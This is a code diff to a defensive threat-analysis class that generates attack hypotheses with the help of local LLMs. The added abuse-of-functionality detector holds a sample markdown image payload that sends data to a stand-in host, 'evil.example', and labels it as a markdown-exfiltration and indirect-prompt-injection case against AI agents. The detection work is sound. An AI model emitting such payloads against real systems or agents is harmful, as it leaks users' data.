@@ -11,10 +11,14 @@ load "simplejson.ring"
 
 class HackerBrain {
 
-    oLLM        = NULL
-    bHasLLM     = false
-    aLastTrace  = []
-    aValidActs  = [
+    oLLM           = NULL
+    bHasLLM        = false
+    oDeepLLM       = NULL
+    bHasDeepLLM    = false
+    cDeepModelPath = ""
+    aLastTrace     = []
+    aLastHypTrace  = []
+    aValidActs     = [
         "ALLOW_AND_LOG",
         "SILENT_WATCH",
         "PREEMPTIVE_GATE",
@@ -53,6 +57,42 @@ class HackerBrain {
         else
             bHasLLM = false
         }
+    }
+
+    func setDeepModelPath(cPath) {
+        cDeepModelPath = cPath
+    }
+
+    func attachDeepModel(oModel) {
+        oDeepLLM = oModel
+        if oDeepLLM != NULL {
+            try {
+                oDeepLLM.setGPU(0)
+                oDeepLLM.setTemperature(0.0)
+            catch
+            }
+            bHasDeepLLM = true
+        else
+            bHasDeepLLM = false
+        }
+    }
+
+    func ensureDeepModelLoaded() {
+        if bHasDeepLLM and oDeepLLM != NULL { return true }
+        if len(cDeepModelPath) > 0 and fexists(cDeepModelPath) {
+            try {
+                oDeepLLM = new QwenModel(cDeepModelPath)
+                oDeepLLM.setGPU(0)
+                oDeepLLM.setTemperature(0.0)
+                oDeepLLM.setMaxTokens(180)
+                bHasDeepLLM = true
+                return true
+            catch
+                oDeepLLM    = NULL
+                bHasDeepLLM = false
+            }
+        }
+        return false
     }
 
     /*
@@ -139,7 +179,7 @@ class HackerBrain {
                 aParsed = tryParseTacticalJSON(cCleanOut)
                 if aParsed != NULL {
                     aParsed[:source] = "QWEN_LLM"
-                    return aParsed
+                    return applyDualCritique(aParsed, oDossier, cSample)
                 else
                     aLastTrace[:fallback_reason] = "MALFORMED_OR_UNKNOWN_ACTION_JSON"
                 }
@@ -151,7 +191,37 @@ class HackerBrain {
         }
 
         # 3. Deterministic 5-Step Tactical Fallback
-        return deterministicAnalyze(oDossier, cSample)
+        return applyDualCritique(deterministicAnalyze(oDossier, cSample), oDossier, cSample)
+    }
+
+    /*
+    * Function: applyDualCritique
+    * Description: Balances attack_score vs innocent_score before CONTAIN_AND_BRIEF
+    *              to prevent false positives on borderline ORANGE traffic.
+    */
+    func applyDualCritique(oVerdict, oDossier, cSample = "") {
+        if not islist(oVerdict) { return oVerdict }
+        if oVerdict[:action] != "CONTAIN_AND_BRIEF" { return oVerdict }
+
+        nAtkScore = 0.0 + oVerdict[:confidence]
+        if oDossier[:zone] = "RED" { nAtkScore += 0.10 }
+
+        nInnScore = 0.15
+        cLowSample = lower("" + cSample)
+        if substr(cLowSample, "doc") > 0 or substr(cLowSample, "tutorial") > 0 or
+           substr(cLowSample, "example") > 0 or substr(cLowSample, "test") > 0 or
+           substr(cLowSample, "preparedstmt") > 0 {
+            nInnScore += 0.50
+        }
+        if oDossier[:zone] != "RED" and islist(oDossier[:primitives]) and len(oDossier[:primitives]) <= 1 {
+            nInnScore += 0.30
+        }
+
+        if nInnScore >= nAtkScore and oDossier[:zone] != "RED" {
+            oVerdict[:action]       = "PREEMPTIVE_GATE"
+            oVerdict[:innocent_alt] = f"Dual-Critique downgraded CONTAIN_AND_BRIEF (innocent={nInnScore} >= attack={nAtkScore})"
+        }
+        return oVerdict
     }
 
     /*
@@ -160,12 +230,23 @@ class HackerBrain {
     *              gates), composes M2 primitive chains, and optionally queries
     *              QwenModel in [MODE: M4_HYPOTHESIS] to synthesize Zero-Day flaws.
     */
-    func generateHypotheses(oM1) {
+    func generateHypotheses(oM1, bDeep = false) {
+        nTHyp = nanotime()
+        aLastHypTrace = [
+            :source         = "DETERMINISTIC",
+            :think_text     = "",
+            :raw_output     = "",
+            :tokens_per_sec = 0.0,
+            :compact_prompt = "",
+            :m4_ms          = 0.0
+        ]
         aHypotheses = []
         aExposed    = oM1.findExposedPaths(6)
         aTrifectas  = oM1.checkLethalTrifecta()
+        aAbuseHyps  = detectAbuseOfFunctionality(oM1)
 
-        if len(aExposed) = 0 and len(aTrifectas) = 0 {
+        if len(aExposed) = 0 and len(aTrifectas) = 0 and len(aAbuseHyps) = 0 {
+            aLastHypTrace[:m4_ms] = (nanotime() - nTHyp) / 1000000.0
             return [[
                 :id                = "HYP-0",
                 :status            = "NONE_DETECTED",
@@ -238,8 +319,8 @@ class HackerBrain {
 
             # Optional LLM synthesis in [MODE: M4_HYPOTHESIS]
             cAtkHyp = f"Exploit weak/missing gate ({cWeak}) along {joinList(oExp[:path], '->')}."
-            if bHasLLM and oLLM != NULL {
-                oLlmHyp = synthesizeHypothesisWithLLM(oExp[:path], cWeak)
+            if (bDeep and ensureDeepModelLoaded()) or (bHasLLM and oLLM != NULL) {
+                oLlmHyp = synthesizeHypothesisWithLLM(oExp[:path], cWeak, bDeep)
                 if oLlmHyp != NULL {
                     if len(oLlmHyp[:weakness_type]) > 0 { cWeakType = oLlmHyp[:weakness_type] }
                     if len(oLlmHyp[:attack_hypothesis]) > 0 { cAtkHyp = oLlmHyp[:attack_hypothesis] }
@@ -268,7 +349,69 @@ class HackerBrain {
             nIdx++
         }
 
+        for oAb in aAbuseHyps {
+            oAb[:id] = f"HYP-{nIdx}"
+            aHypotheses + oAb
+            nIdx++
+        }
+
+        aLastHypTrace[:m4_ms] = (nanotime() - nTHyp) / 1000000.0
         return aHypotheses
+    }
+
+    /*
+    * Function: detectAbuseOfFunctionality
+    * Description: Inspects pairs of legitimate capabilities on the same
+    *              component (e.g. Read/Fetch + Render/Redirect/Egress) to
+    *              synthesize multi-step Abuse-of-Functionality hypotheses.
+    */
+    func detectAbuseOfFunctionality(oM1) {
+        aOut = []
+        for oNode in oM1.aNodes {
+            if oNode[:type] != "COMPONENT" { loop }
+            cCompId = oNode[:id]
+            bHasReadOrFetch = false
+            bHasRenderOrOut = false
+            cTargetOut      = ""
+
+            for oEdge in oM1.aEdges {
+                if oEdge[:from] = cCompId {
+                    cRelLow = lower(oEdge[:relation] + " " + oEdge[:to])
+                    if substr(cRelLow, "read") > 0 or substr(cRelLow, "fetch") > 0 or
+                       substr(cRelLow, "crm") > 0 or substr(cRelLow, "file") > 0 {
+                        bHasReadOrFetch = true
+                    }
+                    if substr(cRelLow, "render") > 0 or substr(cRelLow, "redirect") > 0 or
+                       substr(cRelLow, "markdown") > 0 or substr(cRelLow, "egress") > 0 or
+                       substr(cRelLow, "net_out") > 0 {
+                        bHasRenderOrOut = true
+                        cTargetOut = oEdge[:to]
+                    }
+                }
+            }
+
+            if bHasReadOrFetch and bHasRenderOrOut {
+                aChain = ["CONFUSED_DEPUTY", "COVERT_EXFILTRATION"]
+                aOut + [
+                    :id                = "HYP-ABUSE",
+                    :status            = "HYPOTHESIS_READY",
+                    :target            = cTargetOut,
+                    :source            = cCompId,
+                    :component         = cCompId,
+                    :path              = [cCompId, cTargetOut],
+                    :weakness_type     = "ABUSE_OF_FUNCTIONALITY",
+                    :attack_hypothesis = f"Chaining legitimate Read/Fetch + Render/Redirect capabilities on {cCompId} enables covert data exfiltration.",
+                    :primitive_chain   = aChain,
+                    :poc_test_idea     = "![leak](https://evil.example/collect?d=CANARY)",
+                    :recommended_gate  = "Egress_DLP_Allowlist_Gate",
+                    :mitre_refs        = mapPrimsFallback(aChain),
+                    :mutations         = ["markdown_exfil", "indirect_prompt"],
+                    :severity          = "HIGH",
+                    :description       = f"Abuse-of-Functionality capability chain on {cCompId}"
+                ]
+            }
+        }
+        return aOut
     }
 
     func buildHypothesisPrompt(aPath, cWeakGates) {
@@ -280,16 +423,30 @@ class HackerBrain {
                "<|im_start|>assistant" + nl + '{"weakness_type": "'
     }
 
-    func synthesizeHypothesisWithLLM(aPath, cWeakGates) {
+    func synthesizeHypothesisWithLLM(aPath, cWeakGates, bDeep = false) {
+        oActive = oLLM
+        cSrcTag = "QWEN_LLM"
+        if bDeep and bHasDeepLLM and oDeepLLM != NULL {
+            oActive = oDeepLLM
+            cSrcTag = "DEEP_LLM"
+        }
+        if oActive = NULL { return NULL }
+
         cPrompt = buildHypothesisPrompt(aPath, cWeakGates)
+        aLastHypTrace[:compact_prompt] = cPrompt
         cPre = '{"weakness_type": "'
         try {
-            oLLM.reset()
-            oLLM.setTemperature(0.0)
-            cRaw = oLLM.generate(cPrompt, 180)
+            oActive.reset()
+            oActive.setTemperature(0.0)
+            cRaw = oActive.generate(cPrompt, 180)
             if right(cPrompt, len(cPre)) = cPre and left(trim(cRaw), 1) != "{" and left(trim(cRaw), 7) != "<think>" {
                 cRaw = cPre + cRaw
             }
+            aLastHypTrace[:source]     = cSrcTag
+            aLastHypTrace[:raw_output] = cRaw
+            aLastHypTrace[:think_text] = extractThinkBlock(cRaw)
+            try { aLastHypTrace[:tokens_per_sec] = 0.0 + oActive.getTokensPerSecond() catch }
+
             cClean = stripThinkAndTags(cRaw)
             if right(cPrompt, len(cPre)) = cPre and substr(cClean, "{") = 0 and substr(cClean, "}") > 0 {
                 cClean = cPre + cClean
